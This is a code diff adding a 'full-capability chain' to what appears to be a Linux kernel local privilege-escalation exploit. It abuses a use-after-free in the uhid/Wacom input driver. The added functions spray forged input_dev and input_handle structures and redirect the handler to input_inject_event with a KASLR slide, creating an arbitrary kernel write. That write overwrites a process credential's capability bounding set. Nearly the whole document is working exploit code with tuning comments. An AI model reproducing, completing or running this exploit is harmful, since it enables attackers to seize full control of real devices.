@@ -383,8 +383,51 @@ static void build_fake_dev(unsigned char *buf, size_t len,
     /* event@IDEV_EVENT and grab@IDEV_GRAB stay NULL. */
 }
 
+/*
+ * The EV_PWR chain carrier.
+ *
+ * The pad report still calls input_event() on the reclaimed touch dev, but
+ * that fake dev now has:
+ *
+ *   grab -> H  (fake input_handle in the anchor input_buf)
+ *   vals -> E  (pre-filled EV_PWR input_value in the anchor)
+ *   num_vals=1, max_vals=2, sw[SW_MUTE_DEVICE]=1
+ *
+ * input_event_dispose() appends the pad's EV_SW, flushes because
+ * max_vals-2 is zero, and input_pass_values() delivers the pre-filled
+ * EV_PWR to H->handler->event.  handler->event is input_inject_event(),
+ * whose handle->dev is the fake D in the anchor; D->evbit only admits
+ * EV_PWR, so the chain stores the 8-byte {EV_PWR, code, value} word at
+ * D->vals (an arbitrary kernel address) and drops the EV_SW/SYN tail.
+ *
+ * The pre-filled word is {0x0016, 0xffff, 0x01ffffff}: at
+ * cap_bset-2 it writes ff ff ff ff ff 01 over the low six bytes and
+ * leaves the top two zero, i.e. cap_bset = 0x01ffffffffff.
+ */
+static void build_chain_dev(unsigned char *buf, size_t len,
+                            unsigned long long anchor_base)
+{
+    unsigned long long evbit = 1ULL << EV_SW;
+    unsigned long long swbit = 1ULL << 14;
+    unsigned long long sw_state = 1ULL << 14;
+    unsigned long long grab = anchor_base + UHID_INPUT_DATA + CHAIN_H_OFF;
+    unsigned long long vals = anchor_base + UHID_INPUT_DATA + CHAIN_E_OFF;
+    unsigned num_vals = 1;
+    unsigned max_vals = 2;
+
+    memset(buf, 0, len);
+    memcpy(buf + IDEV_EVBIT, &evbit, 8);
+    memcpy(buf + IDEV_SWBIT, &swbit, 8);
+    memcpy(buf + IDEV_SW, &sw_state, 8);
+    memcpy(buf + IDEV_GRAB, &grab, 8);
+    memcpy(buf + IDEV_NUM_VALS, &num_vals, 4);
+    memcpy(buf + IDEV_MAX_VALS, &max_vals, 4);
+    memcpy(buf + IDEV_VALS, &vals, 8);
+}
+
 /* Push `count` skb-sized chunks across the allowed CPUs. */
-static void spray_fire(unsigned long long vals_target, int syn_zero, int count)
+static void spray_fire(unsigned long long vals_target, int syn_zero, int count,
+                       unsigned long long chain_base)
 {
     unsigned char *buf = malloc(SPRAY_LEN);
     cpu_set_t saved, one;
@@ -392,7 +435,10 @@ static void spray_fire(unsigned long long vals_target, int syn_zero, int count)
 
     if (!buf)
         return;
-    build_fake_dev(buf, SPRAY_LEN, vals_target, syn_zero);
+    if (chain_base)
+        build_chain_dev(buf, SPRAY_LEN, chain_base);
+    else
+        build_fake_dev(buf, SPRAY_LEN, vals_target, syn_zero);
     if (sched_getaffinity(0, sizeof(saved), &saved) < 0) {
         free(buf);
         return;
@@ -422,7 +468,8 @@ static void spray_fire(unsigned long long vals_target, int syn_zero, int count)
  * not be proved.  On 0 the caller must not fire and must treat the run as
  * lost: the pair is already torn down here.
  */
-unsigned long long uaf_arm(unsigned long long target, int syn_zero, int spray_count)
+static unsigned long long uaf_arm_ex(unsigned long long target, int syn_zero,
+                                     int spray_count, unsigned long long chain_base)
 {
     int touch_fd = -1, pad_fd = -1, ev_fd = -1;
     char node[300];
@@ -482,7 +529,7 @@ unsigned long long uaf_arm(unsigned long long target, int syn_zero, int spray_co
     ev_fd = -1;                      /* kfree(input_dev) on this CPU */
 
     trace_start();
-    spray_fire(target, syn_zero, spray_count);
+    spray_fire(target, syn_zero, spray_count, chain_base);
     usleep(20000);
     trace_stop();
     {
@@ -526,6 +573,11 @@ out:
     spray_release();
     free(raw);
     return 0;
+}
+
+unsigned long long uaf_arm(unsigned long long target, int syn_zero, int spray_count)
+{
+    return uaf_arm_ex(target, syn_zero, spray_count, 0);
 }
 
 int uaf_fire(void)
@@ -590,4 +642,180 @@ int write_store_retry(unsigned long long target, int syn_zero, int spray,
     }
     wlog("[!] store %s failed after %d attempts\n", what, STORE_ATTEMPTS);
     return -1;
+}
+
+/* ------------------------------------------------------------------ */
+/* full-capability chain                                              */
+
+static void ch_put16(unsigned char *p, unsigned v)
+{
+    p[0] = (unsigned char)v;
+    p[1] = (unsigned char)(v >> 8);
+}
+
+static void ch_put32(unsigned char *p, unsigned v)
+{
+    p[0] = (unsigned char)v;
+    p[1] = (unsigned char)(v >> 8);
+    p[2] = (unsigned char)(v >> 16);
+    p[3] = (unsigned char)(v >> 24);
+}
+
+static void ch_put64(unsigned char *p, unsigned long long v)
+{
+    ch_put32(p, (unsigned)v);
+    ch_put32(p + 4, (unsigned)(v >> 32));
+}
+
+/*
+ * Build the anchor input_buf.  H/P/D live at fixed offsets inside the
+ * 4096-byte data area; the pre-filled EV_PWR value at E is what the pad
+ * report delivers to D->vals.
+ */
+static void build_chain_payload(unsigned char *b, unsigned long long base,
+                                unsigned long long slide,
+                                unsigned long long target)
+{
+    unsigned long long data = base + UHID_INPUT_DATA;
+    unsigned long long p = data + CHAIN_P_OFF;
+    unsigned long long d = data + CHAIN_D_OFF;
+
+    memset(b, 0, 4096);
+    /* A valid wacom report header; the rest of the buffer is inert data. */
+    b[0] = 0x01;   /* report id */
+    b[1] = 0x01;   /* InRange */
+
+    ch_put64(b + CHAIN_H_OFF + IH_DEV, d);
+    ch_put64(b + CHAIN_H_OFF + IH_HANDLER, p);
+    ch_put32(b + CHAIN_H_OFF + IH_OPEN, 1);
+
+    ch_put64(b + CHAIN_P_OFF + IHANDLER_EVENT, SYM_INJECT_EVENT + slide);
+    ch_put64(b + CHAIN_P_OFF + IHANDLER_EVENTS, 0);
+
+    ch_put64(b + CHAIN_D_OFF + IDEV_EVBIT, 1ULL << EV_PWR);
+    ch_put64(b + CHAIN_D_OFF + IDEV_GRAB, 0);
+    ch_put64(b + CHAIN_D_OFF + IDEV_EVENT, 0);
+    ch_put32(b + CHAIN_D_OFF + IDEV_EVENT_LOCK, 0);
+    ch_put64(b + CHAIN_D_OFF + IDEV_HLIST, d + IDEV_HLIST);
+    ch_put64(b + CHAIN_D_OFF + IDEV_HLIST + 8, d + IDEV_HLIST);
+    ch_put32(b + CHAIN_D_OFF + IDEV_NUM_VALS, 0);
+    ch_put32(b + CHAIN_D_OFF + IDEV_MAX_VALS, 0x1000);
+    ch_put64(b + CHAIN_D_OFF + IDEV_VALS, target);
+    b[CHAIN_D_OFF + IDEV_INHIBITED] = 0;
+
+    /* Pre-filled {EV_PWR, 0xffff, 0x01ffffff}.  At cap_bset-2 this is
+     * ff ff ff ff ff 01 over bset[0..5], i.e. 0x01ffffffffff. */
+    ch_put16(b + CHAIN_E_OFF, EV_PWR);
+    ch_put16(b + CHAIN_E_OFF + 2, 0xffff);
+    ch_put32(b + CHAIN_E_OFF + 4, 0x01ffffff);
+}
+
+static int uhid_input2_raw(int fd, const unsigned char *data, size_t n)
+{
+    static struct uhid_event ev;
+
+    if (n > sizeof(ev.u.input2.data))
+        return -1;
+    memset(&ev, 0, sizeof(ev));
+    ev.type = UHID_INPUT2;
+    ev.u.input2.size = (unsigned short)n;
+    memcpy(ev.u.input2.data, data, n);
+    return write(fd, &ev, sizeof(ev)) < 0 ? -1 : 0;
+}
+
+int chain_anchor_create(int *fd_out, unsigned long long *base_out)
+{
+    unsigned char *raw = malloc(4u << 20);
+
+    if (!raw)
+        return -1;
+    for (int attempt = 0; attempt < 4; attempt++) {
+        int fd;
+        long n;
+        unsigned long long base = 0;
+        int hits;
+
+        /*
+         * uhid_char_open() kzalloc()s the uhid_device, not UHID_CREATE2.
+         * The open must therefore be inside the trace window or the
+         * 9272/16384 record never appears (this was the first hardware
+         * failure: every anchor scan returned hits=0).
+         */
+        trace_start();
+        fd = uhid_open();
+        if (fd < 0) {
+            trace_stop();
+            break;
+        }
+        if (uhid_create(fd, "wacom-chain-anchor", "uhid-chain/1", 0x1101,
+                        RDESC_TOUCH, sizeof(RDESC_TOUCH)) != 0) {
+            trace_stop();
+            close(fd);
+            continue;
+        }
+        usleep(30000);
+        trace_stop();
+        n = trace_read_all(raw, 4u << 20);
+        hits = n > 0 ? scan_uhid_dev(raw, (size_t)n, (int)getpid(), &base) : 0;
+        if (hits == 1) {
+            uhid_pump(fd, 100);
+            usleep(100000);
+            *fd_out = fd;
+            *base_out = base;
+            free(raw);
+            wlog("[+] chain: anchor base=%#llx\n", base);
+            return 0;
+        }
+        wlog("[*] chain: anchor scan attempt %d hits=%d\n", attempt + 1, hits);
+        uhid_destroy(fd);
+        close(fd);
+        usleep(100000);
+    }
+    free(raw);
+    return -1;
+}
+
+int chain_fill_anchor(int fd, unsigned long long base,
+                      unsigned long long slide, unsigned long long target)
+{
+    unsigned char *b = malloc(4096);
+    int rc;
+
+    if (!b)
+        return -1;
+    build_chain_payload(b, base, slide, target);
+    rc = uhid_input2_raw(fd, b, 4096);
+    free(b);
+    usleep(10000);
+    return rc;
+}
+
+int chain_set_bset(unsigned long long cred, unsigned long long slide, int spray)
+{
+    int anchor_fd = -1;
+    unsigned long long base = 0;
+    unsigned long long dev;
+    int rc = -1;
+
+    if (chain_anchor_create(&anchor_fd, &base) != 0)
+        return -1;
+    if (chain_fill_anchor(anchor_fd, base, slide, cred + CRED_CAP_BSET - 2) != 0) {
+        wlog("[!] chain: cannot fill anchor\n");
+        goto out;
+    }
+    dev = uaf_arm_ex(0, 0, spray, base);
+    if (!dev) {
+        wlog("[!] chain: reclaim not confirmed; bset not fired\n");
+        goto out;
+    }
+    if (uaf_fire() != 0) {
+        wlog("[!] chain: pad report failed errno=%d\n", errno);
+        uaf_disarm();
+        goto out;
+    }
+    uaf_disarm();
+    rc = 0;
+out:
+    close(anchor_fd);
+    return rc;
 }
